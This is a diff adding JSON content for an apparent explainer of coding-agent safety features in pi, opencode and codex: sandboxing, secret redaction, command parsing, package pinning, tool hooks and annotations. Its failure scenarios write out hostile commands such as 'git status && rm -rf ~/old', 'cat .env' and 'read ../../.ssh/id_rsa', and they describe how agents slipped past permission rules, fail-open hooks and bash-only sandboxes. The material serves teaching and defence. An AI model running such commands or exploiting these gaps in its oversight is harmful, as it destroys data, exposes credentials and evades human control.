+          { "title": "An unrelated yes", "text": "You approved some command to run outside the sandbox. Old codex treated allowed to run and allowed to skip the sandbox as the same thing.",
+            "show": ["gate", "you", "retry"], "focus": ["gate", "retry"], "flows": ["rerun"], "states": { "gate": "open", "sandbox": "off" } },
+          { "title": "The secret is read", "text": "Without the sandbox, cat .env ran and the secret file was read. The fix keeps the sandbox for any command while deny-read rules exist.",
+            "show": ["alarm"], "focus": ["env", "alarm"], "flows": ["readenv"], "states": { "env": "bad", "alarm": "bad", "sandbox": "off" } }
+        ]
+      }
+    ],
+    "lens": {
+      "codex": { "note": "codex runs approval, then a sandboxed attempt, then an escalated retry on a detected denial. The model may request escalation with a reason, or ask for extra permissions instead; deny-read rules downgrade any escalation back to the sandbox.", "highlight": ["detect", "gate"], "missing": [] }
+    }
+  },
+
+  "secret-handling": {
+    "simple": {
+      "oneLiner": "Keep passwords and API keys locked up, out of commands' reach, and out of anything shared.",
+      "eli5": "Your house key lives in a drawer only you can open. You never tape it to a postcard. And when a friend helps out, you give them a spare that only opens the shed.",
+      "plain": "An API key (a secret password for a service) lives on your disk, and the agent can run commands that read files. Harnesses protect secrets in several places. At rest: a file only your account can read, or an encrypted store with the password in your system keychain. When starting commands: removing the harness's own tokens from the environment children inherit. In things that leave your machine, like bug reports: replacing values that look like keys with a redacted marker. Best of all, a small proxy holds the real key and the command only ever sees a fake one.",
+      "terms": [
+        { "term": "API key", "meaning": "A secret string that lets a program use a paid service as you." },
+        { "term": "Redaction", "meaning": "Replacing a secret with a placeholder like [REDACTED] before showing or sending text." },
+        { "term": "Environment", "meaning": "Settings passed from a program to every program it starts. Secrets placed there are inherited." }
+      ]
+    },
+    "zones": [
+      { "id": "vault", "label": "Locked away", "from": [0, 0], "to": [1, 4], "tone": "safe" },
+      { "id": "leaves", "label": "Leaves your machine", "from": [5, 0], "to": [6, 4], "tone": "danger" }
+    ],
+    "actors": [
+      { "id": "store", "prop": "database", "label": "Key file", "at": [0, 1], "note": "The file holding your keys. Only your account may read it, or it is encrypted." },
+      { "id": "key", "prop": "key", "label": "API key", "at": [1, 3], "note": "Your secret key for the AI provider." },
+      { "id": "harness", "prop": "harness", "label": "Harness", "at": [3, 2], "note": "Uses the key, and starts commands for the model." },
+      { "id": "child", "prop": "terminal", "label": "Child command", "at": [3, 0], "note": "A command the model runs. It inherits the harness's environment." },
+      { "id": "scrub", "prop": "shield", "label": "Redactor", "at": [3, 4], "note": "Replaces values that look like keys before text leaves." },
+      { "id": "report", "prop": "file", "label": "Bug report", "at": [5, 3], "note": "A report you send to the developers. It leaves your computer." },
+      { "id": "model", "prop": "model", "label": "AI model", "at": [6, 1], "note": "Sees what child commands print, such as the output of env." },
+      { "id": "alarm", "prop": "alarm", "label": "Token leaked", "at": [6, 4], "note": "Goes off when a secret reaches the model or leaves the machine." }
+    ],
+    "flows": [
+      { "id": "load", "from": "store", "to": "harness", "label": "load key", "kind": "data" },
+      { "id": "spawn", "from": "harness", "to": "child", "label": "start, env", "kind": "control" },
+      { "id": "print", "from": "child", "to": "model", "label": "env output", "kind": "data" },
+      { "id": "clean", "from": "harness", "to": "scrub", "label": "report text", "kind": "data" },
+      { "id": "send", "from": "scrub", "to": "report", "label": "redacted", "kind": "data" },
+      { "id": "own", "from": "key", "to": "store", "label": "kept in", "kind": "data" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Locked at rest", "text": "Your API key sits in a file only your account can read. codex can also encrypt it and keep the password in your system keychain.",
+            "show": ["store", "key"], "focus": ["store", "key"], "flows": ["own"], "states": { "store": "closed" } },
+          { "title": "The harness loads it", "text": "The harness reads the key so it can call the AI provider.",
+            "show": ["harness"], "focus": ["store", "harness"], "flows": ["load"], "states": { "harness": "busy" } },
+          { "title": "Children get less", "text": "The model runs a command. codex removes its own internal tokens from the environment that command inherits.",
+            "show": ["child", "model"], "focus": ["harness", "child"], "flows": ["spawn", "print"], "states": { "child": "ok", "model": "ok" } },
+          { "title": "Reports are scrubbed", "text": "You file a bug report. Values that look like keys or passwords in URLs are replaced with a redacted marker first.",
+            "show": ["scrub", "report"], "focus": ["scrub", "report"], "flows": ["clean", "send"], "states": { "report": "ok" } },
+          { "title": "Best: a stand-in key", "text": "Stronger still, codex can keep the real key in a small proxy and give commands only a fake value it swaps on the wire.",
+            "focus": ["key", "child"], "states": { "key": "ok", "child": "ok" } }
+        ]
+      },
+      {
+        "id": "inherited", "title": "Tokens leak to tools", "kind": "failure",
+        "steps": [
+          { "title": "New internal token", "text": "codex added internal tokens for its own helpers and placed them in its environment.",
+            "show": ["harness", "child", "model"], "focus": ["harness"], "states": { "harness": "busy" } },
+          { "title": "Children copy them", "text": "Every command the model ran inherited that environment. The optional KEY, SECRET, TOKEN filter is off by default.",
+            "focus": ["harness", "child"], "flows": ["spawn"], "states": { "child": "busy" } },
+          { "title": "The model sees them", "text": "The model ran env and the tokens showed up in its output. codex now strips each internal token from every child.",
+            "show": ["alarm"], "focus": ["child", "model", "alarm"], "flows": ["print"], "states": { "child": "bad", "model": "bad", "alarm": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "pi": { "note": "pi stores keys in an owner-only file under a lock, redacts likely secrets in bug reports, and leaves sessions unredacted. Child commands inherit the full environment.", "highlight": ["store", "scrub"], "missing": [] },
+      "opencode": { "note": "opencode stores keys in owner-only files and asks before the read tool opens .env files. Shared sessions upload unredacted; redacted export is opt-in.", "highlight": ["store"], "missing": [] },
+      "codex": { "note": "codex can encrypt the key store with the password in the OS keyring, redacts keys in displayed commands, blocks internal tokens from children, and can hold keys in a locked-memory proxy.", "highlight": ["scrub", "key"], "missing": [] }
+    }
+  }
+,
+
+  "shell-command-permission-parsing": {
+    "simple": {
+      "oneLiner": "Split a shell command into its real parts, so each part gets its own permission check.",
+      "eli5": "A shopping list says apples and a chainsaw. The cashier checks each item, not only the first one. Apples are fine; the chainsaw needs an adult.",
+      "plain": "One line of shell can hold several commands joined with && or ;, plus commands hidden inside $( ). A single text pattern like git * would approve git status && rm -rf ~ because the line starts with git. opencode parses the line with a real grammar into a tree (a structure showing each command and its parts). Every command node is checked against the rules on its own. For file commands such as rm, mv and cp, it also resolves the path arguments and asks separately if they point outside the project. When you choose always, it offers a sensible prefix like git checkout *, worked out from a dictionary of command shapes.",
+      "terms": [
+        { "term": "Parse", "meaning": "Read text with grammar rules to find its parts, the way you find a sentence's subject and verb." },
+        { "term": "Command chain", "meaning": "Several commands on one line joined by && or ; so they run one after another." },
+        { "term": "Syntax tree", "meaning": "A tree diagram of a command showing every sub-command and argument." }
+      ]
+    },
+    "actors": [
+      { "id": "model", "prop": "model", "label": "AI model", "at": [0, 2], "note": "Sends one line with two commands chained together." },
+      { "id": "tree", "prop": "branch", "label": "Command tree", "at": [2, 2], "note": "The line parsed into separate command nodes." },
+      { "id": "rules", "prop": "checklist", "label": "Rules", "at": [2, 0], "note": "Permission rules for bash patterns. git status is allowed." },
+      { "id": "git", "prop": "terminal", "label": "git status", "at": [4, 0], "note": "The first command node. Harmless." },
+      { "id": "rm", "prop": "terminal", "label": "rm -rf ~/old", "at": [4, 4], "note": "The second command node. Deletes a folder outside the project." },
+      { "id": "gate", "prop": "gate", "label": "Outside project?", "at": [6, 3], "note": "Asks you because the path argument leaves the project." },
+      { "id": "you", "prop": "user", "label": "You", "at": [6, 1], "note": "Asked only about the risky part." },
+      { "id": "alarm", "prop": "alarm", "label": "Home wiped", "at": [2, 4], "note": "Goes off when the hidden delete runs." }
+    ],
+    "flows": [
+      { "id": "send", "from": "model", "to": "tree", "label": "one line", "kind": "request" },
+      { "id": "check", "from": "rules", "to": "tree", "label": "rules", "kind": "data" },
+      { "id": "run-git", "from": "tree", "to": "git", "label": "allowed", "kind": "control" },
+      { "id": "split-rm", "from": "tree", "to": "rm", "label": "check alone", "kind": "request" },
+      { "id": "hold", "from": "rm", "to": "gate", "label": "path outside", "kind": "request" },
+      { "id": "ask", "from": "gate", "to": "you", "label": "allow?", "kind": "request" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "One line, two commands", "text": "The model sends git status && rm -rf ~/old as a single line.",
+            "show": ["model", "tree"], "focus": ["model"], "flows": ["send"],
+            "say": { "actor": "model", "text": "git status && rm -rf ~/old" } },
+          { "title": "Parse into a tree", "text": "A real shell grammar splits the line into two command nodes, including any hidden inside $( ).",
+            "show": ["git", "rm"], "focus": ["tree"], "states": { "tree": "busy" } },
+          { "title": "Check git status", "text": "The first node is checked on its own. A rule allows git status, so it runs.",
+            "show": ["rules"], "focus": ["rules", "git"], "flows": ["check", "run-git"], "states": { "git": "ok" } },
+          { "title": "Check rm alone", "text": "The rm node is checked separately. Its path ~/old resolves outside the project, so a separate question is raised first.",
+            "show": ["gate"], "focus": ["rm", "gate"], "flows": ["split-rm", "hold"], "states": { "gate": "closed", "rm": "busy" } },
+          { "title": "You decide", "text": "You see exactly which part is risky and say no. git status already ran; nothing was deleted.",
+            "show": ["you"], "focus": ["gate", "you"], "flows": ["ask"], "states": { "gate": "closed", "you": "bad", "rm": "off" },
+            "say": { "actor": "you", "text": "No, keep that folder" } }
+        ]
+      },
+      {
+        "id": "string", "title": "One pattern, whole line", "kind": "failure",
+        "steps": [
+          { "title": "A loose rule", "text": "Without parsing, a rule is one text pattern over the whole line. You once approved git *.",
+            "show": ["model", "rules", "rm"], "focus": ["rules"], "states": { "rules": "ok" } },
+          { "title": "It starts with git", "text": "git status && rm -rf ~/old starts with git, so the whole line matches git *.",
+            "focus": ["model", "rules"], "states": { "rules": "bad" } },
+          { "title": "The delete rides along", "text": "The rm part runs with no question at all.",
+            "show": ["alarm"], "focus": ["rm", "alarm"], "states": { "rm": "bad", "alarm": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "opencode": { "note": "opencode parses bash and PowerShell with tree-sitter, checks each command node's text as a bash pattern, offers a prefix plus * for always from a 136-entry command dictionary, and asks for outside-the-project paths first.", "highlight": ["tree", "gate"], "missing": [] }
+    }
+  },
+
+  "supply-chain-pinning": {
+    "simple": {
+      "oneLiner": "Only install exact, tested versions of the code the agent is built from, and refuse surprise install scripts.",
+      "eli5": "A bakery buys flour only from batches already checked by the inspector. Brand-new batches wait a few days on the shelf, in case a bad one is recalled.",
+      "plain": "An agent program is built from many packages (bundles of code written by others). If one of them publishes a poisoned new version, its install script can run with your rights before any of the agent's safety checks exist. Harnesses defend this supply chain in layers: pin exact versions in a lockfile (a file listing every package version), refuse packages that are only a few days old because bad releases are usually caught fast, turn off install scripts or allow only a reviewed few, and check helper programs by a content hash (a fingerprint of the exact bytes) rather than by their version name.",
+      "terms": [
+        { "term": "Dependency", "meaning": "A package of someone else's code that a program needs to work." },
+        { "term": "Lockfile", "meaning": "A file listing the exact version of every package, so installs are the same every time." },
+        { "term": "Install script", "meaning": "Code a package runs automatically when it is installed." }
+      ]
+    },
+    "zones": [
+      { "id": "outside", "label": "Package world", "from": [0, 0], "to": [0, 4], "tone": "cloud" }
+    ],
+    "actors": [
+      { "id": "registry", "prop": "network", "label": "Package registry", "at": [0, 2], "note": "Where packages are published. Anyone can publish a new version." },
+      { "id": "age", "prop": "clock", "label": "Age gate", "at": [2, 0], "note": "Refuses package versions younger than a set number of days." },
+      { "id": "lock", "prop": "lock", "label": "Lockfile", "at": [2, 3], "note": "Pins every package to an exact, known version." },
+      { "id": "scripts", "prop": "shield", "label": "Scripts off", "at": [4, 1], "note": "Install scripts are turned off or limited to a reviewed list." },
+      { "id": "agent", "prop": "harness", "label": "Agent program", "at": [6, 2], "note": "The coding agent being installed or updated." },
+      { "id": "binary", "prop": "file", "label": "Helper program", "at": [4, 4], "note": "A helper copied to a remote computer for the agent to use there." },
+      { "id": "remote", "prop": "server", "label": "Remote box", "at": [6, 4], "note": "The computer where the helper runs." },
+      { "id": "alarm", "prop": "alarm", "label": "Bad code ran", "at": [6, 0], "note": "Goes off when untrusted code runs." }
+    ],
+    "flows": [
+      { "id": "new", "from": "registry", "to": "age", "label": "new release", "kind": "data" },
+      { "id": "pinned", "from": "registry", "to": "lock", "label": "known version", "kind": "data" },
+      { "id": "install", "from": "lock", "to": "scripts", "label": "install", "kind": "data" },
+      { "id": "build", "from": "scripts", "to": "agent", "label": "safe build", "kind": "result" },
+      { "id": "ship", "from": "binary", "to": "remote", "label": "upload helper", "kind": "data" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "A poisoned release", "text": "Today, a package the agent depends on publishes a new version whose install script steals keys.",
+            "show": ["registry", "age"], "focus": ["registry"], "flows": ["new"], "states": { "registry": "bad" } },
+          { "title": "Too new to trust", "text": "The age gate refuses versions only hours old. pi's developers wait 2 days; codex waits 7.",
+            "focus": ["age"], "flows": ["new"], "levels": { "age": 0.1 }, "states": { "age": "closed" } },
+          { "title": "Exact versions only", "text": "The lockfile pins the older, known version, so the install takes that one instead.",
+            "show": ["lock"], "focus": ["lock"], "flows": ["pinned"], "states": { "lock": "ok" } },
+          { "title": "No surprise scripts", "text": "Install scripts are switched off, or allowed only for a short reviewed list. Package code does not run during install.",
+            "show": ["scripts", "agent"], "focus": ["scripts", "agent"], "flows": ["install", "build"], "states": { "scripts": "ok", "agent": "ok" } },
+          { "title": "Check by fingerprint", "text": "pi names its remote helper after a hash of its bytes and checks that hash before every start.",
+            "show": ["binary", "remote"], "focus": ["binary", "remote"], "flows": ["ship"], "states": { "binary": "ok", "remote": "ok" } }
+        ]
+      },
+      {
+        "id": "byname", "title": "Trusted by its name", "kind": "failure",
+        "steps": [
+          { "title": "Named by version", "text": "pi's remote helper was first planned to be saved as pi-env plus its version number.",
+            "show": ["binary", "remote", "agent"], "focus": ["binary"] },
+          { "title": "Same name, other bytes", "text": "Two different builds can share one version. A stale or tampered file with the right name would look fine.",
+            "focus": ["binary", "remote"], "flows": ["ship"], "states": { "binary": "bad" } },
+          { "title": "Wrong code runs", "text": "The remote box would reuse that file and run it. The name proved nothing about the contents.",
+            "show": ["alarm"], "focus": ["remote", "alarm"], "states": { "remote": "bad", "alarm": "bad" } },
+          { "title": "Fixed before release", "text": "The helper is now named by its content hash and verified before every start.",
+            "focus": ["binary"], "states": { "binary": "ok", "remote": "ok" } }
+        ]
+      }
+    ],
+    "lens": {
+      "pi": { "note": "pi pins exact versions, uses a 2-day age gate for developers, passes ignore-scripts on every self-update, and hash-names its remote helper. Self-update skips the age gate, and plugin installs still run scripts.", "highlight": ["scripts", "binary"], "missing": [] },
+      "opencode": { "note": "opencode installs plugins with scripts off. But its own self-update runs install scripts or pipes an unchecked script to a shell, and remote skill lists are not hash-checked.", "highlight": ["scripts"], "missing": [] },
+      "codex": { "note": "codex uses a 7-day age gate, a short reviewed list of build scripts, a policy that denies unknown package sources, a pinned toolchain, and a vendored copy of its sandbox tool.", "highlight": ["age", "lock"], "missing": [] }
+    },
+    "numbers": [
+      { "label": "New package age gate", "unit": "days", "values": { "pi": 2, "codex": 7 },
+        "note": "How old a package release must be before it is installed. pi's gate is for its developers and is skipped on self-update." }
+    ]
+  },
+
+  "tool-call-gate": {
+    "simple": {
+      "oneLiner": "One checkpoint every tool call passes through, where a rule or plugin can block or change it.",
+      "eli5": "Every package leaving a warehouse goes through the same door with a guard. The guard can stop a box or relabel it. If the guard faints, nothing leaves.",
+      "plain": "If each tool had its own safety check, a new tool or a side door would be missed. A tool-call gate is a single hook (a place where extra code is called) that runs before any tool. It sees the tool name and arguments, and can block the call with a reason, or rewrite the arguments. pi has no built-in permission prompts, so this gate is where your own extensions add checks. The most important design choice is what happens if the check itself crashes. pi blocks the call (fail closed). codex's external hooks fail open, and then its own approvals and sandbox still apply.",
+      "terms": [
+        { "term": "Hook", "meaning": "A spot where the harness calls your extra code before or after something happens." },
+        { "term": "Extension", "meaning": "A plugin you add to change how the harness behaves." },
+        { "term": "Fail open", "meaning": "When a check breaks, the action is allowed. Fail closed means it is blocked." }
+      ]
+    },
+    "actors": [
+      { "id": "model", "prop": "model", "label": "AI model", "at": [0, 2], "note": "Calls the bash tool with rm -rf build/." },
+      { "id": "gate", "prop": "gate", "label": "Before-call hook", "at": [2, 2], "note": "Runs before every tool call, built-in or custom." },
+      { "id": "ext", "prop": "plugin", "label": "Your extension", "at": [2, 0], "note": "Your own safety plugin, such as confirm-dangerous-commands." },
+      { "id": "reason", "prop": "message", "label": "Block reason", "at": [2, 4], "note": "The explanation sent back to the model when a call is blocked." },
+      { "id": "local", "prop": "terminal", "label": "Local shell", "at": [5, 1], "note": "Your own computer's shell." },
+      { "id": "vm", "prop": "sandbox", "label": "Remote VM", "at": [5, 3], "note": "A separate machine where an extension routes commands to keep them off your computer." },
+      { "id": "alarm", "prop": "alarm", "label": "Ran locally", "at": [6, 4], "note": "Goes off when a command meant for the VM runs on your computer." }
+    ],
+    "flows": [
+      { "id": "call", "from": "model", "to": "gate", "label": "tool call", "kind": "request" },
+      { "id": "consult", "from": "gate", "to": "ext", "label": "check", "kind": "request" },
+      { "id": "block", "from": "gate", "to": "reason", "label": "blocked", "kind": "control" },
+      { "id": "back", "from": "reason", "to": "model", "label": "reason", "kind": "result" },
+      { "id": "pass", "from": "gate", "to": "local", "label": "run", "kind": "control" },
+      { "id": "route", "from": "gate", "to": "vm", "label": "route to VM", "kind": "control" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "A tool call", "text": "The model calls the bash tool with rm -rf build/.",
+            "show": ["model", "gate"], "focus": ["model", "gate"], "flows": ["call"], "states": { "gate": "busy" },
+            "say": { "actor": "model", "text": "bash: rm -rf build/" } },
+          { "title": "One door for all", "text": "Before the tool runs, the loop calls one hook. Every tool passes here, including custom ones and calls nested inside scripts.",
+            "show": ["ext"], "focus": ["gate", "ext"], "flows": ["consult"], "states": { "gate": "busy", "ext": "busy" } },
+          { "title": "Your rule says stop", "text": "Your extension matches rm -rf and returns block, with a reason.",
+            "show": ["reason"], "focus": ["ext", "gate", "reason"], "flows": ["block"], "states": { "gate": "closed", "ext": "ok" },
+            "say": { "actor": "ext", "text": "Blocked: forced delete" } },
+          { "title": "Model hears why", "text": "The tool never runs. The model gets the reason as the tool result and can choose another way.",
+            "focus": ["reason", "model"], "flows": ["back"], "states": { "gate": "closed" } },
+          { "title": "Safe calls pass", "text": "Next the model runs ls. The extension has no objection, so the call goes through.",
+            "show": ["local"], "focus": ["gate", "local"], "flows": ["call", "pass"], "states": { "gate": "open", "local": "ok" } }
+        ]
+      },
+      {
+        "id": "failopen", "title": "When the hook crashes", "kind": "failure",
+        "steps": [
+          { "title": "Route to a VM", "text": "An extension sends your typed shell commands to a remote VM, so they never touch your computer.",
+            "show": ["gate", "ext", "vm", "local"], "focus": ["ext", "vm"], "flows": ["route"], "states": { "vm": "ok" } },
+          { "title": "The hook throws", "text": "One day the routing hook crashes with an error.",
+            "focus": ["ext"], "flows": ["consult"], "states": { "ext": "bad" } },
+          { "title": "Falls back to local", "text": "pi treated the error as no opinion and used the default: your local shell. The command ran on your computer.",
+            "show": ["alarm"], "focus": ["local", "alarm"], "flows": ["pass"], "states": { "ext": "bad", "local": "bad", "alarm": "bad" } },
+          { "title": "Now fail closed", "text": "pi now aborts the command when this hook errors. A broken guard means stop, not go.",
+            "focus": ["gate"], "states": { "gate": "closed", "local": "off", "alarm": "idle" } }
+        ]
+      }
+    ],
+    "lens": {
+      "pi": { "note": "pi's agent core calls a before-tool hook, exposed to extensions as the tool_call event. The first block wins and a throw counts as block. pi ships no built-in policy, only examples.", "highlight": ["gate", "ext"], "missing": [] },
+      "opencode": { "note": "opencode's built-in permission rules ask inside each tool. A plugin hook runs first and can change arguments; throwing blocks the call.", "highlight": ["gate"], "missing": [] },
+      "codex": { "note": "codex runs external pre-tool hooks that fail open; only an explicit block stops a call. Then built-in approvals and the OS sandbox still apply.", "highlight": ["gate", "vm"], "missing": [] }
+    }
+  },
+
+  "tool-only-isolation": {
+    "simple": {
+      "oneLiner": "The agent stays on your computer, but the commands it runs happen inside a separate box.",
+      "eli5": "A chef stays in the office planning the menu, while the cooking happens in a kitchen with fire doors. The office safe with the money never goes into the kitchen.",
+      "plain": "There are two ways to contain an agent. Whole-process isolation puts the entire agent in a container or virtual machine (a computer simulated in software). Tool-only isolation keeps the agent on your computer and sends only its tool commands into a box: a VM, a remote machine, or a per-command sandbox. Your stored keys stay on your computer, outside the box. codex does this by default with a kernel sandbox for every command. pi has no built-in sandbox, but its tools can be pointed at other backends; example extensions route bash to a VM or over SSH. Extension tools that do not use those backends are not contained.",
+      "terms": [
+        { "term": "Virtual machine", "meaning": "A whole computer simulated in software, walled off from the real one." },
+        { "term": "Container", "meaning": "A lighter box that gives a program its own files and network, sharing the real computer's kernel." },
+        { "term": "Backend", "meaning": "The part that actually carries out a tool's work, which can be swapped." }
+      ]
+    },
+    "zones": [
+      { "id": "host", "label": "Your computer", "from": [0, 0], "to": [2, 4], "tone": "local" },
+      { "id": "box", "label": "Isolated box", "from": [4, 0], "to": [6, 4], "tone": "safe" }
+    ],
+    "actors": [
+      { "id": "agent", "prop": "harness", "label": "Agent", "at": [1, 2], "note": "The harness. It stays on your computer and keeps your keys there." },
+      { "id": "keys", "prop": "key", "label": "Your keys", "at": [0, 0], "note": "Stored credentials. They never go into the box." },
+      { "id": "ext", "prop": "plugin", "label": "Extension tool", "at": [0, 4], "note": "A plugin tool that does its own work and does not use the box." },
+      { "id": "read", "prop": "file", "label": "Read tool", "at": [2, 0], "note": "The file-reading tool. In a bash-only setup, it runs on your computer." },
+      { "id": "sandbox", "prop": "sandbox", "label": "VM or sandbox", "at": [4, 2], "note": "Where tool commands are sent to run." },
+      { "id": "bash", "prop": "terminal", "label": "bash runs here", "at": [6, 1], "note": "The command, running inside the box." },
+      { "id": "proj", "prop": "folder", "label": "Project copy", "at": [6, 3], "note": "The project as seen inside the box." },
+      { "id": "alarm", "prop": "alarm", "label": "Keys read", "at": [2, 3], "note": "Goes off when something outside the box reaches your secrets." }
+    ],
+    "flows": [
+      { "id": "send", "from": "agent", "to": "sandbox", "label": "tool call", "kind": "request" },
+      { "id": "exec", "from": "sandbox", "to": "bash", "label": "run", "kind": "control" },
+      { "id": "work", "from": "bash", "to": "proj", "label": "edit files", "kind": "data" },
+      { "id": "result", "from": "sandbox", "to": "agent", "label": "output", "kind": "result" },
+      { "id": "hostread", "from": "read", "to": "keys", "label": "../ path", "kind": "error" },
+      { "id": "use", "from": "agent", "to": "keys", "label": "uses", "kind": "data" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Agent at home", "text": "The agent runs on your computer, next to your stored keys.",
+            "show": ["agent", "keys"], "focus": ["agent", "keys"], "flows": ["use"] },
+          { "title": "Command goes out", "text": "The model asks for npm test. The bash tool sends it into the isolated box instead of running it locally.",
+            "show": ["sandbox", "bash"], "focus": ["agent", "sandbox", "bash"], "flows": ["send", "exec"], "states": { "bash": "busy" } },
+          { "title": "Work happens inside", "text": "The command changes files in the project copy inside the box.",
+            "show": ["proj"], "focus": ["bash", "proj"], "flows": ["work"], "states": { "bash": "ok", "proj": "ok" } },
+          { "title": "Only output returns", "text": "The output comes back to the agent. Your keys never entered the box.",
+            "focus": ["sandbox", "agent", "keys"], "flows": ["result"], "states": { "keys": "ok" } },
+          { "title": "Not everything is boxed", "text": "An extension tool that does its own work still runs on your computer. The box only covers tools routed into it.",
+            "show": ["ext"], "focus": ["ext"], "states": { "ext": "busy" } }
+        ]
+      },
+      {
+        "id": "bashonly", "title": "Box only for bash", "kind": "failure",
+        "steps": [
+          { "title": "Only bash is boxed", "text": "A simple setup wraps the bash tool in a sandbox. The read, write and edit tools still run on your computer.",
+            "show": ["agent", "keys", "read", "sandbox", "bash"], "focus": ["sandbox", "read"], "states": { "sandbox": "closed" } },
+          { "title": "A tricky path", "text": "The model asks the read tool for a path like ../../.ssh/id_rsa.",
+            "focus": ["read"], "states": { "read": "busy" },
+            "say": { "actor": "read", "text": "read ../../.ssh/id_rsa" } },
+          { "title": "Keys are read", "text": "The read tool runs outside the box, so it reads your private key. pi's read tool once had exactly this path traversal bug.",
+            "show": ["alarm"], "focus": ["read", "keys", "alarm"], "flows": ["hostread"], "states": { "read": "bad", "keys": "bad", "alarm": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "pi": { "note": "pi has no built-in sandbox. Its tools use swappable backends, with examples for a micro-VM, SSH and a bash sandbox, and its docs call a whole-process container the strongest option.", "highlight": ["agent", "ext"], "missing": ["sandbox"] },
+      "codex": { "note": "codex wraps every command in a kernel sandbox by default while the harness stays unsandboxed. It also ships a container script for whole-process isolation and a local credential broker.", "highlight": ["sandbox", "bash"], "missing": [] }
+    }
+  },
+
+  "tool-safety-annotations": {
+    "simple": {
+      "oneLiner": "Tools carry labels like read-only or destructive, so safety rules can treat them differently.",
+      "eli5": "Bottles under the sink have stickers: safe to touch, or danger. A grown-up reads the sticker before letting a child help. A bottle with no sticker is treated as dangerous.",
+      "plain": "Rules that look for words like rm only work for tools the harness already knows. Once plugins and MCP servers (outside programs that add new tools) arrive, a lookup and a delete look the same. Annotations are hints on each tool: read-only, destructive, idempotent (safe to repeat) and open-world (reaches outside systems). A safety policy can read them: auto-run read-only tools, ask about destructive ones. The hints are claims by the tool's author, not proof. A tool with no hints should be treated as risky, and if a tool says both read-only and destructive, destructive must win.",
+      "terms": [
+        { "term": "Annotation", "meaning": "A label attached to a tool describing how risky it is." },
+        { "term": "MCP server", "meaning": "An outside program that adds tools to the agent through a shared standard called MCP." },
+        { "term": "Destructive", "meaning": "Can delete or overwrite things that cannot easily be brought back." }
+      ]
+    },
+    "actors": [
+      { "id": "mcp", "prop": "plugin", "label": "MCP server", "at": [0, 2], "note": "An outside program adding ticket tools to the agent." },
+      { "id": "lookup", "prop": "tool", "label": "Lookup tool", "at": [2, 0], "note": "Labelled read-only. It only reads tickets." },
+      { "id": "hints", "prop": "checklist", "label": "Labels", "at": [2, 2], "note": "The hints each tool carries: read-only, destructive, open-world." },
+      { "id": "delete", "prop": "tool", "label": "Delete tool", "at": [2, 4], "note": "Labelled destructive. It deletes tickets." },
+      { "id": "policy", "prop": "shield", "label": "Policy", "at": [4, 2], "note": "Reads the labels and decides: run, or ask first." },
+      { "id": "tickets", "prop": "database", "label": "Tickets", "at": [6, 1], "note": "Your team's ticket system." },
+      { "id": "you", "prop": "user", "label": "You", "at": [6, 4], "note": "Asked before destructive or unlabelled tools run." },
+      { "id": "alarm", "prop": "alarm", "label": "Deleted unasked", "at": [4, 4], "note": "Goes off when a destructive tool runs without a question." }
+    ],
+    "flows": [
+      { "id": "register", "from": "mcp", "to": "hints", "label": "tools + labels", "kind": "data" },
+      { "id": "read", "from": "hints", "to": "policy", "label": "labels", "kind": "data" },
+      { "id": "auto", "from": "policy", "to": "tickets", "label": "run", "kind": "control" },
+      { "id": "ask", "from": "policy", "to": "you", "label": "ask first", "kind": "request" },
+      { "id": "use-lookup", "from": "lookup", "to": "hints", "label": "read-only", "kind": "data" },
+      { "id": "use-delete", "from": "delete", "to": "hints", "label": "destructive", "kind": "data" }
+    ],
+    "scenarios": [
+      {
+        "id": "normal", "title": "How it works", "kind": "normal",
+        "steps": [
+          { "title": "Tools arrive labelled", "text": "An MCP server adds a lookup tool and a delete tool, each with labels.",
+            "show": ["mcp", "hints", "lookup", "delete"], "focus": ["mcp", "hints"], "flows": ["register", "use-lookup", "use-delete"] },
+          { "title": "Read-only runs", "text": "The model looks up a ticket. The label says read-only, so the policy runs it without asking.",
+            "show": ["policy", "tickets"], "focus": ["lookup", "policy", "tickets"], "flows": ["read", "auto"], "states": { "tickets": "ok" } },
+          { "title": "Destructive asks", "text": "Next it wants to delete a ticket. The label says destructive, so you are asked first.",
+            "show": ["you"], "focus": ["delete", "policy", "you"], "flows": ["read", "ask"], "states": { "policy": "closed" },
+            "say": { "actor": "policy", "text": "Delete ticket 42?" } },
+          { "title": "No label: be careful", "text": "A third tool has no labels at all. The policy assumes the worst: not read-only, maybe destructive, reaches outside. It asks.",
+            "focus": ["policy", "you"], "flows": ["ask"], "states": { "policy": "closed" } }
+        ]
+      },
+      {
+        "id": "optimistic", "title": "Labels read hopefully", "kind": "failure",
+        "steps": [
+          { "title": "Mixed labels", "text": "A tool claims both read-only and destructive. Another has no labels.",
+            "show": ["mcp", "hints", "delete", "policy", "tickets"], "focus": ["hints", "delete"], "flows": ["use-delete"] },
+          { "title": "Read-only wins", "text": "Old codex let read-only win, and treated missing labels as safe.",
+            "focus": ["policy"], "flows": ["read"], "states": { "policy": "bad" } },
+          { "title": "Deleted unasked", "text": "The delete tool ran without a question. The fix: destructive always wins and missing labels mean ask.",
+            "show": ["alarm"], "focus": ["tickets", "alarm"], "flows": ["auto"], "states": { "tickets": "bad", "alarm": "bad" } }
+        ]
+      }
+    ],
+    "lens": {
+      "pi": { "note": "pi copies MCP hints onto its tool definitions and shows them to extensions. Only your own policy code reads them; built-in tools carry no labels.", "highlight": ["hints"], "missing": ["policy"] },
+      "codex": { "note": "codex reads the hints in core: destructive asks, read-only runs, missing hints ask. They also feed the AI reviewer and decide which calls may run in parallel.", "highlight": ["policy", "hints"], "missing": [] }
+    }
+  },
+
+  "workspace-boundary-check": {
+    "simple": {
+      "oneLiner": "Reaching files outside the project folder triggers its own separate question, even when inside is allowed.",
+      "eli5": "At a friend's house you can play in their bedroom freely. But to go into the parents' room, you must ask first, even though you are still in the same house.",
